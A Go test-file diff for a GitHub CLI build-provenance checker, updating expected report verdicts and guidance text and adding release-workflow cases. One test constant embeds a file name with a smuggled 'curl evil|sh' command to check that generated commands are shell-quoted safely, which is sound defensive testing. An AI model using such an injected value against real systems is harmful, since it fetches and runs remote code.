@@ -24,6 +24,8 @@ func renderProvenance(t *testing.T, streams Streams, report ProvenanceReport) st
 	return out.String()
 }
 
+const notSetUp = "Result: Build provenance isn't set up"
+
 func TestProvenanceReportLeadsWithVerdict(t *testing.T) {
 	sha := strings.Repeat("a", 40)
 	twoWorkflows := map[string][]byte{"a.yml": nil, "b.yml": nil}
@@ -32,46 +34,52 @@ func TestProvenanceReportLeadsWithVerdict(t *testing.T) {
 		scan     provenance.WorkflowScan
 		findings []provenance.ConfigurationFinding
 		verdict  string
+		guidance string
 	}{
 		{
 			name:     "missing",
 			scan:     provenance.WorkflowScan{SHA: sha},
 			findings: []provenance.ConfigurationFinding{{State: provenance.StateMissing}, {State: provenance.StateMissing}},
-			verdict:  "Result: 2 publishing steps have no build provenance attestation",
+			verdict:  notSetUp,
+			guidance: "Where to add it",
 		},
 		{
 			name:     "configured wins",
 			scan:     provenance.WorkflowScan{SHA: sha},
 			findings: []provenance.ConfigurationFinding{{State: provenance.StateMissing}, {State: provenance.StateConfigured}},
-			verdict:  "Result: Build provenance attestation is configured",
+			verdict:  "Result: Build provenance is set up",
+			guidance: "gh attestation verify",
 		},
 		{
 			name:     "review only",
 			scan:     provenance.WorkflowScan{SHA: sha},
 			findings: []provenance.ConfigurationFinding{{State: provenance.StateReview}},
-			verdict:  "Result: 1 step might publish; check it manually. These don't fail the check.",
+			verdict:  notSetUp,
+			guidance: "These steps might publish; attest anything they release",
 		},
 		{
 			name:     "unrecognized run steps are not publishers",
 			scan:     provenance.WorkflowScan{SHA: sha, Sources: twoWorkflows},
 			findings: []provenance.ConfigurationFinding{{State: provenance.StateReview, Unrecognized: true}},
-			verdict:  "Result: No publishing steps recognized in 2 workflow files",
+			verdict:  notSetUp,
+			guidance: "subject-path: <path or glob of the files you publish>",
 		},
 		{
-			name:    "no workflows",
-			scan:    provenance.WorkflowScan{SHA: sha, Absent: true},
-			verdict: "Result: No .github/workflows directory on the default branch",
+			name:     "no workflows",
+			scan:     provenance.WorkflowScan{SHA: sha, Absent: true},
+			verdict:  notSetUp,
+			guidance: "The default branch has no .github/workflows directory",
 		},
 	}
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
 			text := renderProvenance(t, Streams{}, ProvenanceReport{Scan: tt.scan, Findings: tt.findings})
 			lines := strings.Split(strings.TrimSpace(text), "\n")
-			if len(lines) < 3 || !strings.HasPrefix(lines[2], tt.verdict) {
+			if len(lines) < 3 || lines[2] != tt.verdict {
 				t.Fatalf("verdict should follow the header, want %q:\n%s", tt.verdict, text)
 			}
-			if !strings.Contains(text, "Scope: workflow files on the default branch only") {
-				t.Fatalf("missing scope:\n%s", text)
+			if !strings.Contains(text, tt.guidance) {
+				t.Fatalf("missing %q:\n%s", tt.guidance, text)
 			}
 		})
 	}
@@ -102,7 +110,7 @@ func TestMissingFindingShowsLocationAndFix(t *testing.T) {
 	}
 }
 
-func TestUnrecognizedRunStepsCollapseUnlessDetailed(t *testing.T) {
+func TestUnrecognizedRunStepsAreListedOnlyInDetail(t *testing.T) {
 	findings := []provenance.ConfigurationFinding{
 		{Workflow: ".github/workflows/ci.yml", Job: "test", State: provenance.StateMissing, Kind: provenance.KindNPM},
 		{Workflow: ".github/workflows/ci.yml", Job: "test", Step: "Test", Line: 21, Command: "pytest", State: provenance.StateReview, Unrecognized: true},
@@ -110,14 +118,13 @@ func TestUnrecognizedRunStepsCollapseUnlessDetailed(t *testing.T) {
 	}
 	report := ProvenanceReport{Scan: provenance.WorkflowScan{SHA: "c"}, Findings: findings}
 	collapsed := renderProvenance(t, Streams{}, report)
-	if !strings.Contains(collapsed, "2 other run steps weren't recognized as publishing") ||
-		!strings.Contains(collapsed, "gh secure provenance --details --repo o/r") || strings.Contains(collapsed, "pytest") {
+	if strings.Contains(collapsed, "not recognized") || strings.Contains(collapsed, "pytest") {
 		t.Fatalf("collapsed:\n%s", collapsed)
 	}
 	report.Details = true
 	detailed := renderProvenance(t, Streams{}, report)
 	lint, test := strings.Index(detailed, "ci.yml:9"), strings.Index(detailed, "ci.yml:21")
-	if lint < 0 || test < lint || !strings.Contains(detailed, "pytest") || strings.Contains(detailed, "--details") {
+	if lint < 0 || test < lint || !strings.Contains(detailed, "Run steps not recognized as publishing") {
 		t.Fatalf("details should list steps in file order:\n%s", detailed)
 	}
 }
@@ -133,7 +140,7 @@ func TestProvenanceLayoutsFollowOutputMode(t *testing.T) {
 		t.Fatalf("plain:\n%s", plain)
 	}
 	terminal := renderProvenance(t, Streams{TerminalOutput: true}, report)
-	for _, want := range []string{"Build Provenance", "ℹ Repository: o/r", "✗ 1 publishing step", "⚠ 1 workflow entry wasn't inspected"} {
+	for _, want := range []string{"Build Provenance", "ℹ Repository: o/r", "✗ Build provenance isn't set up", "⚠ 1 workflow entry wasn't inspected"} {
 		if !strings.Contains(terminal, want) {
 			t.Fatalf("terminal lacks %q:\n%s", want, terminal)
 		}
@@ -186,18 +193,28 @@ jobs:
 `)
 	const quoted = `provenance assist --repo o/r --workflow '.github/workflows/x;curl evil|sh;'\''.yml' --job push --consent`
 	const buildPush = "docker/build-push-action@v6"
+	release := []byte(`permissions:
+  contents: write
+jobs:
+  push:
+    steps:
+      - run: gh release create v1 dist/*
+`)
 	tests := []struct {
 		name, host, want string
 		source           []byte
 		kind, publisher  string
+		subjects         []string
 	}{
-		{"github.com", "github.com", "\n      gh secure " + quoted + "\n", accepted, provenance.KindOCI, buildPush},
-		{"assist needs a github.com remote", "ghe.example.com", "", accepted, provenance.KindOCI, buildPush},
-		{"no explicit permissions", "github.com", "", accepted[len("permissions:\n  contents: read\n"):], provenance.KindOCI, buildPush},
-		{"source unavailable", "github.com", "", nil, provenance.KindOCI, buildPush},
-		{"second YAML document", "github.com", "", append(append([]byte{}, accepted...), "---\nname: other\n"...), provenance.KindOCI, buildPush},
-		{"job permissions not a map", "github.com", "", []byte(strings.Replace(string(accepted), "  push:\n", "  push:\n    permissions: read-all\n", 1)), provenance.KindOCI, buildPush},
-		{"other publisher in an assistable job", "github.com", "", accepted, provenance.KindNPM, ""},
+		{"gh release with literal files", "github.com", "\n      gh secure " + quoted + "\n", release, provenance.KindRelease, "", []string{"dist/*"}},
+		{"gh release without files", "github.com", "", release, provenance.KindRelease, "", nil},
+		{"github.com", "github.com", "\n      gh secure " + quoted + "\n", accepted, provenance.KindOCI, buildPush, nil},
+		{"assist needs a github.com remote", "ghe.example.com", "", accepted, provenance.KindOCI, buildPush, nil},
+		{"no explicit permissions", "github.com", "", accepted[len("permissions:\n  contents: read\n"):], provenance.KindOCI, buildPush, nil},
+		{"source unavailable", "github.com", "", nil, provenance.KindOCI, buildPush, nil},
+		{"second YAML document", "github.com", "", append(append([]byte{}, accepted...), "---\nname: other\n"...), provenance.KindOCI, buildPush, nil},
+		{"job permissions not a map", "github.com", "", []byte(strings.Replace(string(accepted), "  push:\n", "  push:\n    permissions: read-all\n", 1)), provenance.KindOCI, buildPush, nil},
+		{"other publisher in an assistable job", "github.com", "", accepted, provenance.KindNPM, "", nil},
 	}
 	for _, tt := range tests {
 		t.Run(tt.name, func(t *testing.T) {
@@ -210,7 +227,7 @@ jobs:
 				Scan:   provenance.WorkflowScan{SHA: strings.Repeat("e", 40), Sources: sources},
 				Findings: []provenance.ConfigurationFinding{{
 					Workflow: file, Job: "push", State: provenance.StateMissing,
-					Kind: tt.kind, Publisher: tt.publisher, StepID: "build",
+					Kind: tt.kind, Publisher: tt.publisher, StepID: "build", Subjects: tt.subjects,
 				}},
 			})
 			if tt.want == "" && strings.Contains(text, "provenance assist") || !strings.Contains(text, tt.want) {
@@ -223,7 +240,6 @@ jobs:
 func TestProvenanceCommandsNameEnterpriseHosts(t *testing.T) {
 	findings := []provenance.ConfigurationFinding{
 		{Workflow: ".github/workflows/release.yml", Job: "release", State: provenance.StateMissing, Kind: provenance.KindRelease},
-		{Workflow: ".github/workflows/ci.yml", Job: "test", Command: "pytest", State: provenance.StateReview, Unrecognized: true},
 	}
 	scan := provenance.WorkflowScan{SHA: strings.Repeat("a", 40)}
 	enterprise := renderProvenance(t, Streams{}, ProvenanceReport{
@@ -231,7 +247,6 @@ func TestProvenanceCommandsNameEnterpriseHosts(t *testing.T) {
 	})
 	for _, want := range []string{
 		"Build provenance for ghe.example.com/o/r",
-		"GH_HOST=ghe.example.com gh secure provenance --details --repo o/r",
 		"--repo o/r --hostname ghe.example.com",
 	} {
 		if !strings.Contains(enterprise, want) {
@@ -239,7 +254,7 @@ func TestProvenanceCommandsNameEnterpriseHosts(t *testing.T) {
 		}
 	}
 	dotcom := renderProvenance(t, Streams{}, ProvenanceReport{Scan: scan, Findings: findings})
-	if strings.Contains(dotcom, "GH_HOST") || strings.Contains(dotcom, "--hostname") || strings.Contains(dotcom, "github.com/o/r (") {
+	if strings.Contains(dotcom, "--hostname") || strings.Contains(dotcom, "github.com/o/r (") {
 		t.Fatalf("github.com output should not name the host:\n%s", dotcom)
 	}
 }
